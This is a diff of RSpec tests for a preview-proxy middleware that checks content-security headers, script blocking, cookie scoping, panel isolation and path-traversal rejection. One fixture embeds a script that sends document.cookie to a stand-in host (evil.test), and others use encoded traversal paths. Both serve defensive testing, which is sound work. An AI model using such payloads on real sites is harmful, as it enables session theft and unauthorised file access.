@@ -576,13 +576,83 @@ RSpec.describe PreviewProxyMiddleware do
       expect(headers["Content-Type"]).to eq("text/javascript")
     end
 
-    it "applies the shared preview CSP" do
+    it "applies the interactive policy by default" do
       panel = create_panel
       panel.create_version!("index.html" => "<h1>hi</h1>")
 
       _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me"))
 
-      expect(headers["Content-Security-Policy"]).to eq(described_class::PREVIEW_CSP)
+      policy = PreviewSession::Policy.for("interactive")
+      expect(headers["Content-Security-Policy"]).to eq(policy.content_security_policy)
+      expect(headers["Permissions-Policy"]).to eq(policy.permissions_policy)
+      expect(headers["Referrer-Policy"]).to eq("no-referrer")
+      expect(headers["X-Content-Type-Options"]).to eq("nosniff")
+    end
+
+    it "serves the static policy, which blocks scripts, when mode=static" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<script>alert(1)</script>")
+
+      _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "mode=static"))
+
+      expect(headers["Content-Security-Policy"]).to include("script-src 'none'")
+      expect(headers["Content-Security-Policy"]).not_to include("allow-scripts")
+    end
+
+    it "falls back to the default mode for an unknown mode param" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+
+      _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "mode=bogus"))
+
+      expect(headers["Content-Security-Policy"]).to eq(PreviewSession::Policy.for("interactive").content_security_policy)
+    end
+
+    it "rejects path traversal with 403, raw and percent-encoded" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+
+      [ "/../secret", "/%2e%2e/secret", "/css/..%2f..%2fsecret" ].each do |path|
+        status, _, body = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", path: path))
+        expect(status).to eq(403), "expected 403 for #{path}"
+        expect(body.join).not_to include("hi")
+      end
+    end
+
+    it "sets only a host-only, HttpOnly access cookie for a private panel and never a Syrus session cookie" do
+      panel = create_panel(visibility: "private")
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+      token = PreviewPanel::AccessToken.issue(panel)
+
+      _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "token=#{Rack::Utils.escape(token)}"))
+
+      cookies = Array(headers["set-cookie"]).join("\n")
+      expect(cookies).to include("#{described_class::PANEL_ACCESS_COOKIE}=")
+      expect(cookies.downcase).to include("httponly")
+      expect(cookies.downcase).not_to include("domain=")
+      expect(cookies).not_to include("_syrus_session")
+    end
+
+    it "does not serve one panel's files under another panel's origin" do
+      one = create_panel
+      one.create_version!("index.html" => "<h1>one</h1>", "secret.txt" => "one-secret")
+      two = create_panel
+      two.create_version!("index.html" => "<h1>two</h1>")
+
+      status, _, _ = middleware.call(env_for(host: "preview-panel-#{two.id}.lvh.me", path: "/secret.txt"))
+
+      expect(status).to eq(404)
+    end
+
+    it "serves hostile HTML as an inert, nosniff, sandboxed document" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<script>fetch('https://evil.test/'+document.cookie)</script><form action='https://evil.test'></form>")
+
+      _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me"))
+
+      csp = headers["Content-Security-Policy"]
+      expect(csp).to include("connect-src 'none'", "form-action 'none'", "frame-src 'none'", "sandbox allow-scripts")
+      expect(csp).not_to include("allow-same-origin", "allow-top-navigation", "allow-popups", "allow-forms", "allow-downloads")
     end
 
     it "returns 404 for an unknown panel id" do
